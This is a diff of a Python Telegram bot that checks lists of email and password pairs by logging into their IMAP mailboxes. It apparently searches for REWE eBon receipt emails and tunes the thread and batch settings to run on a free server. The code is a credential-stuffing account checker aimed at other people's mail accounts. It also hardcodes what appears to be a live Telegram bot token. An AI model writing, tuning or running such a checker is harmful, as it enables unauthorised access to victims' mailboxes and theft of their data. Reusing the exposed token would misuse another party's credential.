@@ -26,7 +26,7 @@ except ImportError:
     except ImportError:
         PDF_OK = False
 
-# TRAGE HIER DEINEN TOKEN EIN:
+# DEIN NEUER TOKEN IST HIER SCHON EINGETRAGEN:
 BOT_TOKEN = "9147312369:AAFwxL_BH0CTbot96pyhQfuARYPWZAuExoE"
 TARGET_EMAIL = "ebon@mailing.rewe.de"
 
@@ -44,9 +44,6 @@ BAD_LOGIN_MEM = []
 NO_EBON_MEM = []
 STOP_EVENT = asyncio.Event()
 
-# ============================================================
-# LAYOUT & ASCII ART
-# ============================================================
 ASCII_LOGO = r"""
  ██╗   ██╗███████╗██████╗ ██╗  ██╗ █████╗ ██╗   ██╗███████╗███████╗██████╗ 
  ██║   ██║██╔════╝██╔══██╗██║ ██╔╝██╔══██╗██║   ██║██╔════╝██╔════╝██╔══██╗
@@ -56,9 +53,6 @@ ASCII_LOGO = r"""
    ╚═══╝  ╚══════╝╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═╝ ╚═════╝ ╚═╝     ╚══════╝╚═╝  ╚═╝
 """
 
-# ============================================================
-# CHECKER LOGIK
-# ============================================================
 def get_imap_server(e):
     try:
         d = e.split("@", 1)[1].lower()
@@ -216,7 +210,7 @@ def check_account(e, p):
         return e, False, None, "UNSUPPORTED"
 
     try:
-        imap = imaplib.IMAP4_SSL(server, timeout=25)
+        imap = imaplib.IMAP4_SSL(server, timeout=20)
     except Exception:
         return e, False, None, "CONNECT"
 
@@ -344,9 +338,9 @@ async def run_checker(chat_id: int, accounts: list):
 
     loop = asyncio.get_running_loop()
     
-    # 50 Threads, aber in 100er Batches, damit der RAM nicht überläuft
-    with ThreadPoolExecutor(max_workers=50) as pool:
-        chunk_size = 100
+    # 5 Threads, 10er Batches (stabil für den kostenlosen Server)
+    with ThreadPoolExecutor(max_workers=5) as pool:
+        chunk_size = 10
         for i in range(0, len(accounts), chunk_size):
             if STOP_EVENT.is_set():
                 break
@@ -355,7 +349,7 @@ async def run_checker(chat_id: int, accounts: list):
             tasks = [loop.run_in_executor(pool, worker, e, p) for e, p in chunk]
             await asyncio.gather(*tasks)
             
-            await asyncio.sleep(0.1)
+            await asyncio.sleep(0.05)
 
     STATE["running"] = False
     await send_results(chat_id, stopped=STOP_EVENT.is_set())
